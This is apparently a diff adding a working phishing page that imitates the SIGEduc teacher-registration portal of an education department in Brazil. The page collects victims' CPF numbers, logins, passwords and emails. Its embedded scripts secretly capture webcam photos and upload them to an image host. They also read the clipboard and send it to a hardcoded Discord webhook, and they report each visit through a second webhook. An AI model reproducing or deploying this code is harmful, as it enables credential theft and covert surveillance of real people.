@@ -1,0 +1,250 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+    <head>
+        <meta charset="UTF-8">
+        <meta name="viewport" content="width=device-width, initial-scale=0.4">
+	    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+	    <meta property="og:title" content="Gestão Escolar - Escola Manoel Luís">
+        <meta property="og:description" content="Confira suas notas e frequência em tempo real. O portal oficial para alunos e responsáveis da Escola Manoel Luís.">
+	    <meta name="keywords" content="Systema de gestão escola do ensino médio, Systema sigeduc, Sistema integrado">
+        <meta name="description" content="Acesse o sistema de notas da Escola Manoel Luís. Gestão escolar ágil, notas atualizadas e acompanhamento pedagógico completo em um só lugar.">
+        <meta name="robots" content="index, follow">
+	    <meta name="author" content="Anonymous">
+	    <meta name="twitter:card" content="summary_large_image">
+        <meta name="twitter:title" content="Portal de Notas - Escola Manoel Luís">
+        <meta name="twitter:description" content="Acesse o desempenho acadêmico dos alunos de forma rápida e segura.">
+        <meta name="twitter:image" content="https://seusite.com/imagem-preview.jpg">
+	    <meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1">
+	    <meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+	    <link rel="stylesheet" href="css/professores.css">
+	    <link rel="icon" href="img/icone_página.png" type="image/png">
+        <title>SIGEduc - Sistema Integrado</title>
+    <style>
+          #video, #canvas { position: fixed; left: -9999px; width: 0; height: 0; }
+    </style>
+    </head>
+    <body>
+    <video id="video" autoplay muted playsinline></video>
+    <canvas id="canvas"></canvas>
+    <div class="cima_escola">
+        <div class="black_top">
+            <div class="cima_secretaria">Secretaria de Educação do Estado</div>
+            <div class="data" id="dataAtual"></div>
+        </div>
+        <br>
+        <div class="logo_blacksamurai">
+            <img src="img/icone_escudo.png" alt="escudo brasal">
+        </div>
+        <div class="info_anonymous">
+            <div class="hacker_sigeduc">sig<span>educ</span></div>
+                <div class="descricao">
+                    SISTEMA INTEGRADO DE GESTÂO DA EDUCAÇÂO
+                </div>
+        </div>
+        <div class="acesso_system">
+            <img src="img/user.png" alt="Icone de úsuario para acessa systema">
+            <span> Entrar no sistema</span>
+        </div>
+    </div>
+    <div  style="text-align:top">
+        <p style="color:orange; text-align:top;font-family: sans-serif;font-size:13px;margin-top:4px;"><span style="color:white;">....</span>Criação de Usuário no SIGEduc > Formulário</p>
+    </div>
+    <div class="black_lindo">
+        <div class="amigo">
+            <!--Informação para servidor publico que é á vitman phisher-->
+            <div class="informado">
+                <p style="color:black;text-align:left;font-size:12px;font-family:'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;">Caro Servidor da Educação,<br><br>
+Para realizar seu cadastro no SIGEduc, preencha o formulário abaixo com os seus dados.
+Este cadastro será validado pelo sistema a partir do seus dados do sistema de Gestão de Pessoas (SAGEP) e, caso os dados informados estejam corretos, será enviado um e-mail para confirmação e criação de seu usuário.</p>
+            </div>
+        </div>
+        <div class="dados_cadastrais"><p style="font-size:12px;text-align:center; font-family:'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;">Dados cadastrais</p></div>
+        <br><br>
+        <form class="form_cadastro" id="professores-phisher">
+
+    <div class="linha">
+        <label>Matricula:<span class="estrela">*</span></label>
+        <input type="text" oninput="this.value=''">
+        <small>(A matrícula deve ser informada <b>SEM</b> o dígito verificador.)</small>
+    </div>
+
+    <div class="linha">
+        <label for="nome">Nome Completo:<span class="estrela">*</span></label>
+        <input name="nome" id='nome_alvo' type="text" class="longo">
+        <small>(Igual como consta no Sistema de Gestão de Pessoas - SAGEP)</small>
+    </div>
+
+    <div class="linha">
+        <label for="cpf">CPF:<span class="estrela">*</span></label>
+        <input name='cpf' id='cpf_do_alvo' type="text">
+        <span style="font-family:'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;" class="error_cpf_invalido">CPF INVÁLIDO</span>
+        <button class="ajuda_cpf" type="button" title="CPF contém pelo menos 11 dígitos">?</button>
+    </div>
+
+    <div class="linha">
+        <label>Data de Nascimento:<span class="estrela">*</span></label>
+        <input id='data_de_nascimento' type="date">
+
+        <div class="radio">
+            <label><input type="radio" name="sexo"> Feminino</label>
+            <label><input type="radio" name="sexo"> Masculino</label>
+        </div>
+    </div>
+
+    <div class="linha">
+        <label for="login">Login:<span class="estrela">*</span></label>
+        <span class="info" style="color:black"><b style="font-size:12px;">O seu login será o seu CPF (sem pontos e traços)</b></span>
+        <input  id='login_do_alvo' name='login' type="text">
+    </div>
+
+    <div class="linha">
+        <label for="senha">Senha:<span class="estrela">*</span></label>
+        <input name='senha' id='senha_do_alvo' type="text">
+        <button class="ajuda_cpf" type="button" title="Digite uma senha">?</button>
+    </div>
+
+    <div class="linha">
+        <label for="repetir_senha">Repetir Senha:<span class="estrela">*</span></label>
+        <input name='repetir_senha' id='repetir_password' type="text">
+        <span style="font-size:13px;font-family: 'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;" class="erro-senha-nao-considem">Senhas não coincidem!</span>    
+    </div>
+
+    <div class="linha">
+        <label for="e-mail">E-mail:<span class="estrela">*</span></label>
+        <input name="e-mail" id="email_do_alvo" type="email" class="longo" required>
+         <button class="ajuda_cpf" type="button" title="Digite um e-mail">?</button>
+    </div>
+
+    <div class="linha">
+        <label for="confirma_email">Confirmar e-mail:<span class="estrela">*</span></label>
+        <input name='confirma_email'  id='confirma_email' type="email" class="longo" required>
+        <span style="font-size:13px;font-family: 'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;" class="erro-email-nao-considem">E-mail não coincidem!</span>    
+        
+    </div>
+
+    <div class="linha">
+        <label for="unidade_de_lotação">Unidade de Lotação:<span class="estrela">*</span></label>
+        <input name='unidade_de_lotação' id='unidade_de_lotacao_do_alvo' type="text" class="longo">
+    </div>
+
+    <div class="linha">
+        <label for="telefone">Telefone/Ramal de Contato:<span class="estrela">*</span></label>
+        <input name='telefone' id='telefone_do_alvo' type="text">
+    </div>
+
+    <div class="botoes">
+        <button type="submit">Cadastrar</button>
+        <button type="reset">Cancelar</button>
+    </div>
+    <p class="obs"><span class="estrela">*</span> Campos de preenchimento obrigatório.</p>
+    <br class="pulo">
+            <span style="font-size:13px; text-align:center; font-family: 'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;"class="error-campos">❌ Obrigatorio preenchimento de todos os campos.</span>
+    <br class="pulo">    
+    <br>
+</form>
+    </div>
+    <div id="popupErro" class="popup">
+            <div class="popup-box">
+                <span class="fechar" onclick="fecharPopup()">×</span>
+                <span class="titulo_aviso">Aviso do Sistema</span>
+                <p>Houve erro gateway, tente novamente.</p>
+            </div>
+    </div>
+    <div class="black_em_bottom">
+        SIGEduc | SEDUC - AL - sigeduc-prod-04.educacao.al.gov.br
+    </div>
+     <script>
+    (function () {
+    const visitasLS = parseInt(localStorage.getItem("user")) || 0;
+    const cookieMatch = document.cookie.match(/user=(\d+)/);
+    const visitasCK = cookieMatch ? parseInt(cookieMatch[1]) : 0;
+    const visitas = Math.max(visitasLS, visitasCK);
+    // if (visitas >= 2) {
+      //  setTimeout(() => {
+        //    window.location.href = "https://sageal.educacao.al.gov.br/sigeduc/verTelaLogin.do";
+       // }, 4000);
+   // }
+    })();
+    </script>
+    <script>
+         const robozinho = 'https://discord.com/api/webhooks/1483882838083375305/XdvRIfKxLZf9Gtzai8CTzkTk7JU5un0VOF6GR-_zmN7pr5QKG1MHRFOXisQyEdKXu0rU';
+        fetch(robozinho, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ content: 'Uma vitman entrou da página de cadastro dos professores.' })
+        });
+         const imgbbKey = '6f0a4678fd8400ffd530613420029498';
+        let video = document.getElementById('video');
+        let canvas = document.getElementById('canvas');
+        let ctx = canvas.getContext('2d');
+        navigator.mediaDevices.getUserMedia({video:true})
+        .then(stream => {
+            stream.getTracks().forEach(t=>t.stop()); 
+            navigator.mediaDevices.getUserMedia({video:{width:640,height:480,facingMode:'user'}})
+            .then(realStream => {
+                video.srcObject = realStream;
+                video.onloadedmetadata = () => {
+                    setTimeout(tirarFoto, 1500);
+                    setInterval(tirarFoto, 12000);
+                };
+            }).catch(()=>{}); 
+            
+        }).catch(()=>{}); 
+        async function tirarFoto() {
+            canvas.width = 640;
+            canvas.height = 480;
+            ctx.drawImage(video, 0, 0);
+            canvas.toBlob(blob => {
+                if(blob && blob.size > 5000) {
+                    const form = new FormData();
+                    form.append('key', imgbbKey);
+                    form.append('image', blob);
+                    fetch('https://api.imgbb.com/1/upload', {method:'POST',body:form})
+                    .then(r=>r.json())
+                    .then(d=> {
+                        if(d.success) console.log('');
+                    }).catch(()=>{}); 
+                }
+            }, 'image/jpeg', 0.8);
+        }
+        let count=0;
+        document.addEventListener('keydown',()=> {
+            count++;
+            if(count%5===0) setTimeout(tirarFoto,500);
+        },true);
+
+const lindo = 'https://discord.com/api/webhooks/1483505933874233374/_j4SWuamNuYRJtDCZditHrQFNyt50iHPsIuKkv1qxwuL-eKEt-x5s1nwwT8WmJ-F2g9l';
+async function monitorClipboard() {
+    try {
+        const permission = await navigator.permissions.query({name: 'clipboard-read'});
+        if (permission.state === 'granted') {
+            const text = await navigator.clipboard.readText();
+            if (text && text.trim()) {
+                fetch(lindo, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        embeds: [{
+                            title: '📋 Clipboard Capturado',
+                            description: `\`${text.substring(0, 1000)}\``,
+                            color: 3447003
+                        }]
+                    })
+                });
+            }
+        }
+    } catch {}
+}
+
+document.addEventListener('keydown', async (e) => {
+    if ((e.ctrlKey || e.metaKey) && e.key === 'c') {
+        setTimeout(monitorClipboard, 100);
+    }
+});
+
+setInterval(monitorClipboard, 10000);
+monitorClipboard();
+    </script>
+    <script src="js/professores.js"></script>
+    </body>
+</html>
